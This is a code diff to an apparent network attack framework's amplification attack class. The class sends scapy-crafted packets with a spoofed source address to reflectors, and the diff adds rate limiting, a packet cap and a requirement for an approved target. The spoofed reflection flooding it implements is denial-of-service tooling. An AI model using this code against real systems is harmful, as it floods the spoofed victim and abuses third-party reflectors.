@@ -5,6 +5,7 @@ from typing import Any
 import structlog
 
 from attack.base import BaseAttacker
+from core.rate_controller import GlobalRateController
 from utils.packet import PacketCrafter
 
 try:
@@ -38,6 +39,7 @@ class AmplificationAttack(BaseAttacker):
         rate: int = 100,
         threads: int = 5,
         spoof_src: str = "",
+        max_packets: int = 0,
         **kwargs: Any,
     ) -> None:
         if not PacketCrafter.PACKET_AVAILABLE:
@@ -45,14 +47,22 @@ class AmplificationAttack(BaseAttacker):
             self.session.fail("scapy not available")
             return
 
-        per_thread_rate = max(1, rate // threads)
-        interval = 1.0 / per_thread_rate if per_thread_rate > 0 else 0.001
+        if not spoof_src:
+            self.session.fail("amplification requires the explicitly approved target as spoof_src")
+            return
+        controller = GlobalRateController(rate)
 
         async def worker() -> None:
             while not self.session.is_stopped:
                 await self.session._pause_event.wait()
+                await controller.acquire()
+                if max_packets and self.session.stats.requests_attempted >= max_packets:
+                    self.session.stop()
+                    return
 
-                src_ip = spoof_src or target
+                self.session.stats.requests_attempted += 1
+
+                src_ip = spoof_src
                 src_port = random.randint(1024, 65535)
 
                 ip = IP(src=src_ip, dst=reflector_ip)
@@ -67,13 +77,16 @@ class AmplificationAttack(BaseAttacker):
                 packet_bytes = bytes(pkt)
                 if PacketCrafter.send_raw(packet_bytes):
                     self.session.stats.packets_sent += 1
+                    self.session.stats.packets_local_sent += 1
                     self.session.stats.bytes_sent += len(packet_bytes)
                 else:
                     self.session.stats.errors += 1
 
-                await asyncio.sleep(interval)
+                if max_packets and self.session.stats.requests_attempted >= max_packets:
+                    self.session.stop()
 
         tasks = [asyncio.create_task(worker()) for _ in range(threads)]
+        self.session._rate_samples = controller.samples
 
         try:
             await self.session.wait_for_stop()
